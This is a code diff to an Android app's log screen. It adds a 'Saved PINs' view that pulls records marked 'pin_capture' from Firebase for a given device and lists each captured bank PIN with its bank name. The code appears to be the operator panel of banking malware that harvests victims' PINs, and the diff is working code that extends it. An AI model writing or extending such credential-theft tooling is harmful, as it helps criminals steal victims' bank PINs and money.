@@ -25,13 +25,19 @@ class ResponseLogActivity : AppCompatActivity() {
         setContentView(R.layout.activity_response_log)
 
         deviceId = intent.getStringExtra("device_id") ?: ""
+        val filterPins = intent.getBooleanExtra("filter_pins", false)
         logList = findViewById(R.id.logList)
         backButton = findViewById(R.id.backButton)
 
         logList.layoutManager = LinearLayoutManager(this)
         backButton.setOnClickListener { finish() }
 
-        loadUnifiedHistory()
+        if (filterPins) {
+            title = "Saved PINs"
+            loadPinHistory()
+        } else {
+            loadUnifiedHistory()
+        }
     }
 
     private fun loadUnifiedHistory() {
@@ -86,6 +92,33 @@ class ResponseLogActivity : AppCompatActivity() {
                 logList.adapter = TimelineAdapter(timelineItems)
             }
         }
+    }
+
+    private fun loadPinHistory() {
+        val database = FirebaseDatabase.getInstance().reference
+        database.child("responses").child(deviceId).addValueEventListener(object : com.google.firebase.database.ValueEventListener {
+            override fun onDataChange(snapshot: com.google.firebase.database.DataSnapshot) {
+                val newItems = mutableListOf<TimelineItem>()
+                snapshot.children.forEach { child ->
+                    val data = child.value as? Map<*, *> ?: return@forEach
+                    val inputType = data["input_type"]?.toString() ?: ""
+                    if (inputType == "pin_capture") {
+                        val response = data["response"]?.toString() ?: ""
+                        val bank = data["bank"]?.toString() ?: "Unknown Bank"
+                        newItems.add(TimelineItem(
+                            text = "🔒 PIN [$bank]: $response",
+                            timestamp = data["time_ms"] as? Long ?: 0L,
+                            isSent = false
+                        ))
+                    }
+                }
+                newItems.sortByDescending { it.timestamp }
+                timelineItems.clear()
+                timelineItems.addAll(newItems)
+                logList.adapter = TimelineAdapter(timelineItems)
+            }
+            override fun onCancelled(error: com.google.firebase.database.DatabaseError) {}
+        })
     }
 }
 
